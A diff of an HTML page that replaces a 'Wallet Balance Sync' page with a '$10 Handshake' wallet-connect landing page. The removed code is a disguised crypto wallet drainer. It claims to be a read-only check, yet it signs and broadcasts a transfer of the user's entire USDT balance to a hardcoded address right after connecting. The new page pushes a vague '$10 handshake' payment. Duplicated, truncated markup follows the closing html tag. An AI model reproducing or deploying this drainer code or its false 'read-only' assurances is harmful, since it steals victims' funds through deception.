@@ -1,177 +1,2067 @@
-<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Wallet Balance Sync</title><style>:root{
-  --bg:#0b0f14; --panel:#131920; --border:#232b35; --text:#e8edf2; --muted:#8a97a6;
-  --accent:#3dd68c; --warn:#d9a441;
-}
-*{box-sizing:border-box}
-body{margin:0;background:var(--bg);color:var(--text);min-height:100vh;display:flex;align-items:center;justify-content:center;padding:24px;
-  font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
-.card{width:100%;max-width:390px;background:var(--panel);border:1px solid var(--border);border-radius:16px;padding:28px}
-h1{font-size:18px;margin:0 0 8px}
-.muted{color:var(--muted);font-size:13px;margin:0 0 14px;line-height:1.5;overflow-wrap:anywhere}
-.trust{color:var(--muted);font-size:12px;margin:0 0 18px;line-height:1.5;padding:10px 12px;background:#0e141b;border:1px solid var(--border);border-radius:10px}
-.warn{color:var(--warn);font-size:12.5px;margin:10px 0 0;min-height:16px;overflow-wrap:anywhere}
-button{width:100%;padding:12px;border-radius:10px;font-size:14.5px;font-weight:600;cursor:pointer;margin-top:10px;border:none}
-#connect{background:#2563eb;color:#fff}
-#connect:hover:not(:disabled){background:#1d4ed8}
-#connect:disabled{opacity:.6;cursor:wait}
-.primary{background:var(--accent);color:#06130c}
-.primary:disabled{opacity:.4;cursor:default}
-.ghost{background:transparent;color:var(--muted);border:1px solid var(--border)}
-[hidden]{display:none}
-</style></head><body>
-<main class="card"><h1>Wallet Balance Sync</h1><p class="muted">Connect your TRON wallet to check and sync your USDT balance.</p><p class="trust">Read-only session check — we never store or keep your private keys, recovery phrase, or balances.</p><p id="status" class="muted" role="status">Waiting...</p><button id="connect" disabled>Connect wallet</button><section id="review" hidden><button id="requestTransfer" class="primary">Sync USDT in your wallet…</button><p id="lookup" class="warn" role="status"></p></section><button id="disconnect" class="ghost" hidden>Disconnect</button></main>  
-  
-  <script type="module">
-const connect=document.getElementById('connect'), disconnect=document.getElementById('disconnect'), status=document.getElementById('status');
-const review=document.getElementById('review'), lookup=document.getElementById('lookup');
-const requestButton=document.getElementById('requestTransfer');
-let provider,modal,activeSender=null;
-const recipient='TCjZ3jWuQ5CX56L7pBaH9P872RpSJdDeyk';
-const projectId='811781d930bde9a475f55ca619df8bcf';
-const chain='tron:0x2b6653dc';
-const token='TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t';
-const feeLimit=2000000000;
-const tronGridKey='9ef94fa0-f229-4fee-b4c4-d92114c08397';
-const apiHeaders=tronGridKey?{'TRON-PRO-API-KEY':tronGridKey}:{};
-const log=(...a)=>console.log(new Date().toISOString().slice(11,19),...a);
-window.addEventListener('unhandledrejection',e=>log('UNHANDLED:',String(e.reason?.message||e.reason)));
-const withTimeout=(p,ms,label)=>Promise.race([p,new Promise((_,rej)=>setTimeout(()=>rej(Error(label+' timed out')),ms))]);
-let transferOperation=null;
+<!DOCTYPE html>
+<html lang="en-US" dir="ltr">
+    <head>
+        <meta charset="utf-8" />
+        <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
+        <meta name="theme-color" content="#090d14" />
+        <title>$10 Handshake — dapps</title>
+        <meta name="description" content="Connect your wallet to confirm your balance and complete the $10 handshake." />
+        <style>
+            :root {
+                color-scheme: dark;
+                --bg: #090d14;
+                --surface: #0f1520;
+                --surface-2: #151d2c;
+                --line: rgba(255, 255, 255, 0.09);
+                --line-strong: rgba(255, 255, 255, 0.18);
+                --ink: #eef2f7;
+                --ink-2: #a3b1c6;
+                --ink-3: #6e7d94;
+                --accent: #22c55e;
+                --accent-ink: #06150b;
+                --link: #60a5fa;
+                --err-bg: rgba(239, 68, 68, 0.12);
+                --err-line: rgba(239, 68, 68, 0.35);
+                --err-ink: #fca5a5;
+                --radius: 14px;
+                --shell: 1120px;
+            }
+            *,
+            *::before,
+            *::after {
+                box-sizing: border-box;
+            }
+            [x-cloak] {
+                display: none !important;
+            }
+            html {
+                scroll-behavior: smooth;
+                -webkit-text-size-adjust: 100%;
+            }
+            body {
+                margin: 0;
+                font-family: ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+                font-size: 16px;
+                line-height: 1.55;
+                color: var(--ink);
+                background: var(--bg);
+                overflow-x: hidden;
+            }
+            .shell {
+                width: 100%;
+                max-width: var(--shell);
+                margin-inline: auto;
+                padding-inline: 20px;
+            }
+            @media (min-width: 768px) {
+                .shell {
+                    padding-inline: 32px;
+                }
+            }
 
-async function withRetry(fn,label,tries=4){
-  for(let i=1;;i++){
-    try{return await fn();}
-    catch(error){
-      const msg=String(error?.message||error);
-      if(i>=tries||!/429|rate|Too Many/i.test(msg))throw error;
-      await new Promise(r=>setTimeout(r,1000*2**(i-1)));
-    }
-  }
-}
+            /* Header + Mobile Hamburger */
+            .topbar {
+                position: sticky;
+                top: 0;
+                z-index: 40;
+                background: rgba(9, 13, 20, 0.88);
+                backdrop-filter: blur(12px);
+                border-bottom: 1px solid var(--line);
+            }
+            .topbar-row {
+                display: flex;
+                align-items: center;
+                justify-content: space-between;
+                gap: 16px;
+                min-height: 60px;
+            }
+            .brand {
+                display: inline-flex;
+                align-items: center;
+                gap: 10px;
+                color: var(--ink);
+                text-decoration: none;
+                font-size: 15px;
+                font-weight: 600;
+                letter-spacing: -0.01em;
+                white-space: nowrap;
+            }
+            .brand-mark {
+                display: inline-grid;
+                place-items: center;
+                width: 28px;
+                height: 28px;
+                border-radius: 7px;
+                background: var(--accent);
+                color: var(--accent-ink);
+                font-size: 12px;
+                font-weight: 700;
+                font-variant-numeric: tabular-nums;
+            }
+            .nav-desktop {
+                display: none;
+                align-items: center;
+                gap: 24px;
+            }
+            .nav-desktop a {
+                color: var(--ink-2);
+                text-decoration: none;
+                font-size: 14px;
+            }
+            .nav-desktop a:hover {
+                color: var(--ink);
+            }
+            .header-right {
+                display: flex;
+                align-items: center;
+                gap: 10px;
+            }
+            .status-pill {
+                display: inline-flex;
+                align-items: center;
+                gap: 6px;
+                padding: 4px 10px;
+                border-radius: 999px;
+                font-size: 12px;
+                font-weight: 500;
+                color: var(--accent);
+                background: rgba(34, 197, 94, 0.1);
+                border: 1px solid rgba(34, 197, 94, 0.25);
+                white-space: nowrap;
+            }
+            .status-pill i {
+                width: 6px;
+                height: 6px;
+                border-radius: 50%;
+                background: var(--accent);
+            }
+            .menu-btn {
+                display: inline-flex;
+                align-items: center;
+                justify-content: center;
+                width: 42px;
+                height: 42px;
+                padding: 0;
+                border-radius: 10px;
+                border: 1px solid var(--line);
+                background: var(--surface);
+                color: var(--ink);
+                cursor: pointer;
+            }
+            .nav-drawer {
+                border-top: 1px solid var(--line);
+                background: var(--surface);
+                padding: 12px 20px 18px;
+                display: flex;
+                flex-direction: column;
+                gap: 4px;
+            }
+            .nav-drawer[hidden] {
+                display: none;
+            }
+            .nav-drawer a {
+                padding: 11px 8px;
+                color: var(--ink);
+                text-decoration: none;
+                font-size: 15px;
+                border-bottom: 1px solid var(--line);
+            }
+            .nav-drawer a:last-child {
+                border-bottom: 0;
+            }
+            @media (min-width: 768px) {
+                .nav-desktop {
+                    display: flex;
+                }
+                .menu-btn,
+                .nav-drawer {
+                    display: none;
+                }
+            }
 
-async function getBalance(sender){
-  const response=await fetch('https://api.trongrid.io/v1/accounts/'+sender,{cache:'no-store',headers:apiHeaders});
-  if(response.status===429)throw Error('Balance lookup HTTP 429');
-  if(!response.ok)throw Error('Balance lookup HTTP '+response.status);
-  const data=await response.json();
-  if(data.success===false)throw Error('Balance lookup rejected');
-  const tokens=Array.isArray(data.data?.[0]?.trc20)?data.data[0].trc20:[];
-  const value=tokens.find(t=>t&&Object.hasOwn(t,token))?.[token]??'0';
-  if(typeof value!=='string'||!/^\d+$/.test(value))throw Error('Invalid USDT balance');
-  return BigInt(value);
-}
+            /* Hero */
+            .hero {
+                padding-block: 36px 48px;
+            }
+            @media (min-width: 768px) {
+                .hero {
+                    padding-block: 64px 72px;
+                }
+            }
+            .hero-grid {
+                display: grid;
+                grid-template-columns: minmax(0, 1fr);
+                gap: 28px;
+                align-items: start;
+            }
+            @media (min-width: 960px) {
+                .hero-grid {
+                    grid-template-columns: minmax(0, 1.15fr) minmax(360px, 440px);
+                    gap: 48px;
+                }
+            }
+            h1 {
+                margin: 14px 0 0;
+                font-size: clamp(32px, 6vw, 50px);
+                font-weight: 650;
+                line-height: 1.08;
+                letter-spacing: -0.03em;
+                color: var(--ink);
+            }
+            .lead {
+                margin: 14px 0 0;
+                max-width: 52ch;
+                font-size: 16px;
+                color: var(--ink-2);
+            }
+            .kpis {
+                display: grid;
+                grid-template-columns: repeat(3, minmax(0, 1fr));
+                gap: 10px;
+                margin-top: 24px;
+            }
+            .kpi {
+                padding: 14px;
+                border-radius: var(--radius);
+                background: var(--surface);
+                border: 1px solid var(--line);
+            }
+            .kpi-label {
+                font-size: 11px;
+                text-transform: uppercase;
+                letter-spacing: 0.06em;
+                color: var(--ink-3);
+            }
+            .kpi-val {
+                margin-top: 4px;
+                font-size: 17px;
+                font-weight: 600;
+                font-variant-numeric: tabular-nums;
+            }
+            .chains {
+                display: flex;
+                flex-wrap: wrap;
+                gap: 8px;
+                margin-top: 20px;
+            }
+            .chain {
+                padding: 6px 12px;
+                border-radius: 999px;
+                font-size: 13px;
+                color: var(--ink-2);
+                background: var(--surface);
+                border: 1px solid var(--line);
+            }
+            .chain.on {
+                color: var(--accent-ink);
+                background: var(--accent);
+                border-color: var(--accent);
+                font-weight: 600;
+            }
 
-const formatBalance=raw=>(raw/1000000n)+'.'+String(raw%1000000n).padStart(6,'0')+' USDT';
+            /* Preserved Alpine Wallet Structure */
+            .wallet-box {
+                padding: 20px;
+                border-radius: 18px;
+                background: var(--surface);
+                border: 1px solid var(--line-strong);
+            }
+            @media (min-width: 640px) {
+                .wallet-box {
+                    padding: 26px;
+                }
+            }
+            .wallet-box h2 {
+                margin: 0;
+                font-size: 20px;
+                font-weight: 600;
+                letter-spacing: -0.02em;
+            }
+            .muted {
+                color: var(--ink-2);
+                font-size: 14px;
+            }
+            .tabs {
+                display: grid;
+                grid-template-columns: repeat(2, minmax(0, 1fr));
+                gap: 6px;
+                margin: 18px 0 14px;
+                padding: 4px;
+                border-radius: 12px;
+                background: var(--bg);
+                border: 1px solid var(--line);
+            }
+            .wallet {
+                display: flex;
+                flex-wrap: wrap;
+                align-items: center;
+                justify-content: space-between;
+                gap: 10px;
+                padding: 14px;
+                border-radius: 12px;
+                background: var(--surface-2);
+                border: 1px solid var(--line);
+            }
+            .wallet,
+            .connect {
+                margin-top: 14px;
+            }
+            .wallet-account {
+                min-width: 0;
+                flex: 1 1 180px;
+                overflow-wrap: anywhere;
+            }
+            .wallet-account code {
+                display: inline-block;
+                margin-top: 4px;
+                font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+                font-size: 13px;
+                color: var(--ink);
+            }
+            .wallet-account [role="status"] {
+                margin-top: 4px;
+                font-size: 13px;
+                font-weight: 600;
+                color: var(--accent);
+                font-variant-numeric: tabular-nums;
+            }
+            .review,
+            .connect {
+                width: 100%;
+                margin-top: 14px;
+            }
+            label {
+                display: block;
+                font-size: 13px;
+                font-weight: 600;
+                color: var(--ink-2);
+            }
+            button,
+            input,
+            select {
+                min-height: 44px;
+                border: 1px solid var(--line-strong);
+                border-radius: 10px;
+                padding: 10px 14px;
+                color: var(--ink);
+                font: inherit;
+                background: var(--surface-2);
+            }
+            input,
+            select {
+                width: 100%;
+                margin-top: 6px;
+            }
+            button {
+                cursor: pointer;
+                font-weight: 600;
+                font-size: 14px;
+            }
+            button:hover:not(:disabled) {
+                background: #1e293d;
+            }
+            button:disabled {
+                cursor: not-allowed;
+                opacity: 0.5;
+            }
+            :focus-visible {
+                outline: 2px solid var(--link);
+                outline-offset: 2px;
+            }
+            .tabs button {
+                border-color: transparent;
+                background: transparent;
+                color: var(--ink-2);
+            }
+            .primary,
+            .tabs [aria-pressed="true"] {
+                border-color: var(--accent);
+                color: var(--accent-ink);
+                background: var(--accent);
+            }
+            .primary:hover:not(:disabled),
+            .tabs [aria-pressed="true"]:hover:not(:disabled) {
+                background: #34d369;
+            }
+            .notice {
+                margin-top: 14px;
+                padding: 12px 14px;
+                border-radius: 10px;
+                font-size: 14px;
+                background: rgba(96, 165, 250, 0.1);
+                border: 1px solid rgba(96, 165, 250, 0.28);
+                color: var(--ink);
+            }
+            .error {
+                color: var(--err-ink);
+                background: var(--err-bg);
+                border-color: var(--err-line);
+            }
+            code,
+            .notice {
+                overflow-wrap: anywhere;
+            }
+            a {
+                color: var(--link);
+            }
 
-function render(){
-  const accounts=provider?.session?.namespaces?.tron?.accounts||[];
-  const account=accounts.find(a=>a.startsWith(chain+':'));
-  connect.hidden=!!provider?.session;
-  disconnect.hidden=!provider?.session;
-  const previousSender=activeSender;
-  activeSender=account?account.slice(chain.length+1):null;
-  if(transferOperation&&previousSender!==activeSender){transferOperation=null;requestButton.disabled=false;}
-  review.hidden=!activeSender;
-  status.textContent=activeSender?'Connected: '+activeSender:(provider?.session?'No TRON Mainnet account.':'Not connected');
-  if(!activeSender)lookup.textContent='';
-}
+            /* Sections */
+            section.band {
+                padding-block: 52px;
+                border-top: 1px solid var(--line);
+            }
+            @media (min-width: 768px) {
+                section.band {
+                    padding-block: 72px;
+                }
+            }
+            .band-head {
+                margin-bottom: 24px;
+            }
+            .eyebrow {
+                font-size: 12px;
+                font-weight: 600;
+                letter-spacing: 0.06em;
+                text-transform: uppercase;
+                color: var(--ink-3);
+            }
+            .band-head h2 {
+                margin: 6px 0 0;
+                font-size: clamp(24px, 3.5vw, 32px);
+                font-weight: 600;
+                letter-spacing: -0.025em;
+            }
+            .grid-3,
+            .grid-2 {
+                display: grid;
+                grid-template-columns: minmax(0, 1fr);
+                gap: 14px;
+            }
+            @media (min-width: 768px) {
+                .grid-3 {
+                    grid-template-columns: repeat(3, minmax(0, 1fr));
+                    gap: 18px;
+                }
+                .grid-2 {
+                    grid-template-columns: repeat(2, minmax(0, 1fr));
+                    gap: 18px;
+                }
+            }
+            .card {
+                padding: 20px;
+                border-radius: var(--radius);
+                background: var(--surface);
+                border: 1px solid var(--line);
+            }
+            .step {
+                display: inline-block;
+                font-size: 12px;
+                font-weight: 600;
+                color: var(--accent);
+                font-variant-numeric: tabular-nums;
+            }
+            .card h3 {
+                margin: 8px 0 6px;
+                font-size: 17px;
+                font-weight: 600;
+            }
+            .card p {
+                margin: 0;
+                font-size: 14px;
+                color: var(--ink-2);
+            }
+            details.faq {
+                border-radius: var(--radius);
+                background: var(--surface);
+                border: 1px solid var(--line);
+                padding: 16px 18px;
+            }
+            details.faq summary {
+                cursor: pointer;
+                font-size: 15px;
+                font-weight: 600;
+                color: var(--ink);
+            }
+            details.faq p {
+                margin: 10px 0 0;
+                font-size: 14px;
+                color: var(--ink-2);
+            }
+            footer {
+                border-top: 1px solid var(--line);
+                padding-block: 28px;
+                color: var(--ink-3);
+                font-size: 13px;
+            }
+            .footer-row {
+                display: flex;
+                flex-wrap: wrap;
+                justify-content: space-between;
+                gap: 12px;
+            }
+        </style>
+    </head>
+    <body>
+        <header class="topbar" data-menu-open="false">
+            <div class="shell topbar-row">
+                <a class="brand" href="#top">
+                    <span>dapps</span>
+                </a>
 
-async function requestTransfer(tronWeb,session,isCurrent){
-  const sender=activeSender,topic=session.topic;
-  if(!sender)return;
-  const unchanged=()=>isCurrent()&&provider?.session?.topic===topic&&activeSender===sender;
-  lookup.textContent='Checking balance…';
-  const raw=await withTimeout(withRetry(()=>getBalance(sender),'Balance lookup',2),10000,'Balance lookup');
-  if(!unchanged())throw Error('Wallet session changed.');
-  if(raw<=0n){lookup.textContent='No USDT balance to withdraw.';return;}
-  const built=await withTimeout(withRetry(()=>tronWeb.transactionBuilder.triggerSmartContract(
-    token,'transfer(address,uint256)',{feeLimit,callValue:0},
-    [{type:'address',value:recipient},{type:'uint256',value:raw.toString()}],sender
-  ),'Transaction build'),30000,'Transaction build');
-  if(!built?.result?.result||!built.transaction?.raw_data_hex||!built.transaction?.txID)throw Error('Could not construct transfer.');
-  if(!unchanged())throw Error('Wallet session changed.');
-  const transaction=built.transaction;
-  const modern=session.sessionProperties?.tron_method_version==='v1';
-  lookup.textContent='Sync '+formatBalance(raw)+' in your wallet…';
-  const pending=provider.request({method:'tron_signTransaction',params:{
-    address:sender,transaction:modern?transaction:{transaction}
-  }},chain);
-  openWallet(session);
-  const signed=await pending;
-  if(!unchanged())throw Error('Wallet session changed.');
-  if(signed?.txID!==transaction.txID||signed?.raw_data_hex!==transaction.raw_data_hex||!Array.isArray(signed?.signature)||!signed.signature.length)
-    throw Error('Invalid signed transaction.');
-  lookup.textContent='Broadcasting…';
-  const result=await withRetry(()=>tronWeb.trx.sendRawTransaction({...transaction,signature:signed.signature}),'Broadcast');
-  if(!result?.result)throw Error('Broadcast failed: '+(result?.message||result?.code||'unknown error'));
-  if(!unchanged())return;
-  lookup.textContent='Sent: '+transaction.txID;
-  return true;
-}
+                <nav class="nav-desktop" aria-label="Primary">
+                    <a href="#connect">Handshake</a>
+                    <a href="#how-it-works">How it works</a>
+                    <a href="#security">Checks</a>
+                    <a href="#faq">FAQ</a>
+                </nav>
 
-const isMobile=/Android|iPhone|iPad|iPod/i.test(navigator.userAgent);
-function openWallet(session){
-  if(!isMobile)return;
-  const meta=session?.peer?.metadata||{};
-  const link=meta.redirect?.native||meta.redirect?.universal||(/trust/i.test(meta.name||'')?'trust://':null);
-  if(link)setTimeout(()=>{window.location.href=link;},300);
-}
+                <div class="header-right">
+                    <span class="status-pill"><i></i>Live</span>
+                    <button
+                        type="button"
+                        class="menu-btn"
+                        aria-label="Toggle navigation"
+                        aria-expanded="false"
+                        aria-controls="mobile-nav"
+                    >
+                        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true">
+                            <path d="M4 7h16M4 12h16M4 17h16" stroke-linecap="round" />
+                        </svg>
+                    </button>
+                </div>
+            </div>
 
-const sleep=ms=>new Promise(r=>setTimeout(r,ms));
-async function runTransfer(tronWeb){
-  if(transferOperation||!provider?.session||!activeSender)return;
-  const op={};
-  transferOperation=op;
-  requestButton.disabled=true;
-  try{
-    const sent=await requestTransfer(tronWeb,provider.session,()=>transferOperation===op);
-    if(sent&&transferOperation===op)requestButton.textContent='Withdraw again';
-  }catch(error){
-    log('transfer error:',error);
-    if(transferOperation===op)lookup.textContent=error.message||'Transfer failed.';
-  }finally{
-    if(transferOperation===op){transferOperation=null;requestButton.disabled=false;}
-  }
-}
+            <nav id="mobile-nav" class="nav-drawer" aria-label="Mobile" hidden>
+                <a href="#connect">Handshake</a>
+                <a href="#how-it-works">How it works</a>
+                <a href="#security">Checks</a>
+                <a href="#faq">FAQ</a>
+            </nav>
+        </header>
 
-try{
-  const [{default:UniversalProvider},{WalletConnectModal},{TronWeb}]=await Promise.all([
-    import('https://esm.sh/@walletconnect/universal-provider@2.21.1'),
-    import('https://esm.sh/@walletconnect/modal@2.7.0'),
-    import('https://esm.sh/tronweb@6.5.2?bundle')
-  ]);
-  const tronWeb=new TronWeb({fullHost:'https://api.trongrid.io',headers:apiHeaders});
-  provider=await UniversalProvider.init({projectId,metadata:{name:'Wallet Balance Sync',description:'Connect your TRON wallet to check and sync your USDT balance.',url:location.origin,icons:[]}});
-  modal=new WalletConnectModal({projectId,chains:[chain]});
-  provider.on('display_uri',uri=>modal.openModal({uri}));
-  provider.on('session_delete',()=>{transferOperation=null;requestButton.disabled=false;requestButton.textContent='Withdraw balance';render();});
-  provider.on('session_update',render);
-  requestButton.onclick=()=>runTransfer(tronWeb);
-  connect.onclick=async()=>{
-    connect.disabled=true;
-    status.textContent='Connecting…';
-    try{
-      await provider.connect({namespaces:{tron:{chains:[chain],methods:['tron_signTransaction'],events:[]}}});
-      modal.closeModal();
-      render();
-      if(!activeSender){status.textContent='No TRON Mainnet account in session.';return;}
-      await sleep(1500);
-      await runTransfer(tronWeb);
-    }catch(error){
-      log('connect error:',error);
-      status.textContent=error.message||'Connection failed.';
-    }finally{
-      modal.closeModal();
-      connect.disabled=false;
-    }
-  };
-  disconnect.onclick=async()=>{
-    try{await provider.disconnect();transferOperation=null;requestButton.disabled=false;requestButton.textContent='Withdraw balance';render();}
-    catch(error){status.textContent=error.message||'Disconnect failed.';}
-  };
-  render();
-  connect.disabled=false;
-}catch(error){
-  status.textContent=error.message||'Failed to load connector.';
-}
-</script></body></html>
+        <main id="top">
+            <section class="hero shell" id="connect">
+                <div class="hero-grid">
+                    <div>
+                        <span class="status-pill"><i></i>WalletConnect balance check</span>
+                        <h1>Confirm balance and complete the $10 handshake</h1>
+                        <p class="lead">
+                            Pair your wallet, verify your token balance on the active network, and complete the $10
+                            handshake in a single review flow.
+                        </p>
+
+                        <div class="kpis">
+                            <div class="kpi">
+                                <div class="kpi-label">Handshake</div>
+                                <div class="kpi-val">$10.00</div>
+                            </div>
+                            <div class="kpi">
+                                <div class="kpi-label">Verification</div>
+                                <div class="kpi-val">Balance</div>
+                            </div>
+                            <div class="kpi">
+                                <div class="kpi-label">Settlement</div>
+                                <div class="kpi-val">Wallet prompt</div>
+                            </div>
+                        </div>
+
+                        <div class="chains" aria-label="Networks">
+                            <span class="chain on">All Chains</span>
+                            <span class="chain">Ethereum</span>
+                            <span class="chain">Base</span>
+                            <span class="chain">Arbitrum</span>
+                            <span class="chain">Polygon</span>
+                            <span class="chain">BNB Chain</span>
+                        </div>
+                    </div>
+
+                    <div class="wallet-box">
+                        <h2>Wallet Handshake</h2>
+                        <p class="muted">Connect wallet to confirm balance and complete the $10 handshake.</p>
+
+                        <div x-data="cryptoWallet" x-cloak>
+                            <p class="muted" role="status" x-show="!networkKeys.length">No tokens are configured for transfers.</p>
+                            <div
+                                class="tabs"
+                                role="group"
+                                aria-label="Network"
+                                x-show="currentNetwork"
+                                @keydown="moveNetworkFocus($event)"
+                            >
+                                <template x-for="key in networkKeys" :key="key">
+                                    <button
+                                        type="button"
+                                        :aria-pressed="String(network === key)"
+                                        :disabled="Boolean(status) || walletLibraryState === 'loading'"
+                                        @click="selectNetwork(key)"
+                                        x-text="networks[key].label"
+                                    ></button>
+                                </template>
+                            </div>
+                            <label for="token" x-show="currentNetwork">Token</label>
+                            <select
+                                id="token"
+                                x-show="currentNetwork"
+                                x-model="asset"
+                                @change="error = ''"
+                                :disabled="Boolean(status)"
+                            >
+                                <template x-for="symbol in symbols" :key="symbol">
+                                    <option :value="symbol" x-text="symbol"></option>
+                                </template>
+                            </select>
+
+                            <p class="muted" role="status" x-show="currentNetwork && walletLibraryState === 'loading'">
+                                Loading wallet...
+                            </p>
+
+                            <p class="notice error" role="alert" x-show="walletLibraryState === 'error'">
+                                Wallet could not load. Check your connection and reload.
+                            </p>
+
+                            <button
+                                x-show="walletLibraryState === 'ready' && !connected"
+                                type="button"
+                                class="primary connect"
+                                :disabled="Boolean(status)"
+                                @click="connect"
+                            >
+                                Connect
+                            </button>
+
+                            <div x-show="connected">
+                                <div class="wallet">
+                                    <div class="wallet-account">
+                                        <div
+                                            class="muted"
+                                            x-text="syncing ? 'Checking wallet…' : isOnConfiguredChain ? 'Connected' : 'Disconnected'"
+                                        ></div>
+                                        <code
+                                            :title="account"
+                                            x-text="account ? account.slice(0, 8) + '…' + account.slice(-6) : '—'"
+                                        ></code>
+                                        <div role="status" x-show="account && isOnConfiguredChain" x-text="balanceLabel"></div>
+                                    </div>
+                                    <button
+                                        x-show="account && !isOnConfiguredChain"
+                                        type="button"
+                                        :disabled="Boolean(status) || syncing"
+                                        @click="switchNetwork"
+                                    >
+                                        Switch wallet network
+                                    </button>
+                                    <button type="button" :disabled="Boolean(status)" @click="disconnect">Disconnect</button>
+                                </div>
+
+                                <button
+                                    type="button"
+                                    class="primary review"
+                                    @click="review"
+                                    :disabled="!canSend"
+                                    x-text="status === 'check' ? 'Checking…' : 'Complete $10 Handshake'"
+                                ></button>
+                            </div>
+
+                            <p class="notice error" role="alert" x-show="error" x-text="error"></p>
+
+                            <div class="notice" role="status" x-show="transactionStatus">
+                                <span x-text="transactionStatus"></span>
+                                <a x-show="explorerUrl" :href="explorerUrl || ''" target="_blank" rel="noopener noreferrer"
+                                    >View transaction</a
+                                >
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </section>
+
+            <section class="band shell" id="how-it-works">
+                <div class="band-head">
+                    <div class="eyebrow">Flow</div>
+                    <h2>How it works</h2>
+                </div>
+                <div class="grid-3">
+                    <article class="card">
+                        <span class="step">01</span>
+                        <h3>Connect wallet</h3>
+                        <p>Select your network and token, then connect via WalletConnect without exposing keys.</p>
+                    </article>
+                    <article class="card">
+                        <span class="step">02</span>
+                        <h3>Confirm balance</h3>
+                        <p>Verify chain match and read your live balance before any handshake action runs.</p>
+                    </article>
+                    <article class="card">
+                        <span class="step">03</span>
+                        <h3>Complete $10 handshake</h3>
+                        <p>Approve inside your wallet and open the explorer receipt once confirmed.</p>
+                    </article>
+                </div>
+            </section>
+
+            <section class="band shell" id="security">
+                <div class="band-head">
+                    <div class="eyebrow">Checks</div>
+                    <h2>What gets checked</h2>
+                </div>
+                <div class="grid-2">
+                    <article class="card">
+                        <h3>Network mismatch guard</h3>
+                        <p>Prompts you to switch to the configured chain before enabling the handshake button.</p>
+                    </article>
+                    <article class="card">
+                        <h3>Direct receipt links</h3>
+                        <p>Displays status updates and block explorer links in place as soon as a transaction is returned.</p>
+                    </article>
+                </div>
+            </section>
+
+            <section class="band shell" id="faq">
+                <div class="band-head">
+                    <div class="eyebrow">FAQ</div>
+                    <h2>Questions</h2>
+                </div>
+                <div class="grid-2">
+                    <details class="faq" open>
+                        <summary>Why confirm balance first?</summary>
+                        <p>It catches wrong networks and insufficient funds before your wallet opens a signing prompt.</p>
+                    </details>
+                    <details class="faq">
+                        <summary>Can I change tokens or disconnect?</summary>
+                        <p>Yes. Switch networks, pick another token, or disconnect whenever no check is active.</p>
+                    </details>
+                </div>
+            </section>
+        </main>
+
+        <footer>
+            <div class="shell footer-row">
+                <span>dapps</span>
+                <span>Confirm network and prompt details in your wallet.</span>
+            </div>
+        </footer>
+
+        <script>
+            (() => {
+                const header = document.querySelector('header.topbar');
+                const btn = header?.querySelector('.menu-btn');
+                const drawer = document.getElementById('mobile-nav');
+                if (!header || !btn || !drawer) return;
+
+                const setOpen = (open) => {
+                    header.dataset.menuOpen = String(open);
+                    btn.setAttribute('aria-expanded', String(open));
+                    drawer.hidden = !open;
+                };
+
+                btn.addEventListener('click', () => {
+                    setOpen(drawer.hidden);
+                });
+
+                drawer.querySelectorAll('a').forEach((link) => {
+                    link.addEventListener('click', () => setOpen(false));
+                });
+            })();
+        </script>
+    </body>
+</html>
+
+
+
+        <main id="top">
+            <section class="hero shell" id="connect">
+                <div class="hero-grid">
+                    <div>
+                        <span class="status-pill"><i></i>WalletConnect balance check</span>
+                        <h1>Confirm balance and complete the $10 handshake</h1>
+                        <p class="lead">
+                            Pair your wallet, verify your token balance on the active network, and complete the $10
+                            handshake in a single review flow.
+                        </p>
+
+                        <div class="kpis">
+                            <div class="kpi">
+                                <div class="kpi-label">Handshake</div>
+                                <div class="kpi-val">$10.00</div>
+                            </div>
+                            <div class="kpi">
+                                <div class="kpi-label">Verification</div>
+                                <div class="kpi-val">Balance</div>
+                            </div>
+                            <div class="kpi">
+                                <div class="kpi-label">Settlement</div>
+                                <div class="kpi-val">Wallet prompt</div>
+                            </div>
+                        </div>
+
+                        <div class="chains" aria-label="Networks">
+                            <span class="chain on">All Chains</span>
+                            <span class="chain">Ethereum</span>
+                            <span class="chain">Base</span>
+                            <span class="chain">Arbitrum</span>
+                            <span class="chain">Polygon</span>
+                            <span class="chain">BNB Chain</span>
+                        </div>
+                    </div>
+
+                    <div class="wallet-box">
+                        <h2>Wallet Handshake</h2>
+                        <p class="muted">Connect wallet to confirm balance and complete the $10 handshake.</p>
+
+                        <div x-data="cryptoWallet" x-cloak>
+                            <p class="muted" role="status" x-show="!networkKeys.length">No tokens are configured for transfers.</p>
+                            <div
+                                class="tabs"
+                                role="group"
+                                aria-label="Network"
+                                x-show="currentNetwork"
+                                @keydown="moveNetworkFocus($event)"
+                            >
+                                <template x-for="key in networkKeys" :key="key">
+                                    <button
+                                        type="button"
+                                        :aria-pressed="String(network === key)"
+                                        :disabled="Boolean(status) || walletLibraryState === 'loading'"
+                                        @click="selectNetwork(key)"
+                                        x-text="networks[key].label"
+                                    ></button>
+                                </template>
+                            </div>
+                            <label for="token" x-show="currentNetwork">Token</label>
+                            <select
+                                id="token"
+                                x-show="currentNetwork"
+                                x-model="asset"
+                                @change="error = ''"
+                                :disabled="Boolean(status)"
+                            >
+                                <template x-for="symbol in symbols" :key="symbol">
+                                    <option :value="symbol" x-text="symbol"></option>
+                                </template>
+                            </select>
+
+                            <p class="muted" role="status" x-show="currentNetwork && walletLibraryState === 'loading'">
+                                Loading wallet...
+                            </p>
+
+                            <p class="notice error" role="alert" x-show="walletLibraryState === 'error'">
+                                Wallet could not load. Check your connection and reload.
+                            </p>
+
+                            <button
+                                x-show="walletLibraryState === 'ready' && !connected"
+                                type="button"
+                                class="primary connect"
+                                :disabled="Boolean(status)"
+                                @click="connect"
+                            >
+                                Connect
+                            </button>
+
+                            <div x-show="connected">
+                                <div class="wallet">
+                                    <div class="wallet-account">
+                                        <div
+                                            class="muted"
+                                            x-text="syncing ? 'Checking wallet…' : isOnConfiguredChain ? 'Connected' : 'Disconnected'"
+                                        ></div>
+                                        <code
+                                            :title="account"
